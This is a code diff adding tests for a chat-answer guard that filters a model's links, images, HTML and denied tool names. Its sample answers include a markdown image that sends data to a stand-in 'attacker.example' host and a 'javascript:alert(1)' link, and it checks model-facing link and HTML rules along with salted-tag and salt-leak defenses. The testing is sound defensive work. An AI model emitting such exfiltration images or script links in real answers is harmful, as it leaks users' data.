@@ -7,6 +7,7 @@ import { test } from 'node:test';
 import { encodeBase64Text } from '../chatContent.ts';
 import type { ChatMessage, ToolResultPart } from '../types.ts';
 import { createChatGuard } from './chatGuard.ts';
+import type { ChatGuard } from './chatGuard.ts';
 
 const fileOf = (name: string, type: string, text: string) => ({
   type: 'file' as const, name, url: `data:${type};base64,${encodeBase64Text(text)}`,
@@ -112,4 +113,35 @@ test('an answer may give an address a text part of an image result holds as a fi
   for (const [answer, allowed] of table) {
     assert.equal(guard.checkAnswer(answer).ok, allowed, answer);
   }
+});
+
+test('an interface that keeps foreign addresses as text gets the whole answer, and no link it may not draw', () => {
+  const guard = createChatGuard({ denyPatterns: ['place_order'] }, { foreignAddresses: 'text' });
+  const answers = [
+    'Download it on [GitHub](https://github.com/tensorpass/aiconnect/releases).', 'See github.com/tensorpass/aiconnect.',
+    'Add `<script src="https://cdn.jsdelivr.net/npm/x"></script>`.', '![x](https://attacker.example/p.png?d=1)',
+    'Write to someone@shop.example.',
+  ];
+  for (const answer of answers) {
+    assert.deepEqual(guard.checkAnswer(answer), { ok: true }, answer);
+    assert.deepEqual(guard.answerStream().add(`${answer} `), { ok: true }, answer);
+    assert.equal(createChatGuard().checkAnswer(answer).ok, false, answer);
+  }
+  for (const href of ['https://github.com/x', 'javascript:alert(1)', 'mailto:someone@shop.example']) {
+    assert.equal(guard.linkAllowed(href), false, href);
+  }
+  assert.deepEqual(guard.checkAnswer('I call place_order.'), { ok: false, reason: 'denied', detail: 'place_order' });
+  assert.equal(guard.checkAnswer(`The code is ${guard.salt}.`).ok, false);
+  assert.equal(guard.checkAnswer(`</instructions-${guard.salt}>`).ok, false);
+});
+
+test('the model may write an outside address and code only where the interface shows them as text', () => {
+  const rulesOf = (guard: ChatGuard) => String(guard.forModel([{ role: 'system', content: 'Help.' }])[0].content);
+  const strict = rulesOf(createChatGuard());
+  assert.match(strict, /Link only to pages of this site/);
+  assert.match(strict, /no images and no HTML/);
+  const text = rulesOf(createChatGuard({}, { foreignAddresses: 'text' }));
+  assert.match(text, /address of another site, write it in full/);
+  assert.match(text, /HTML and any other code in a code block/);
+  assert.doesNotMatch(text, /Link only|no HTML/);
 });
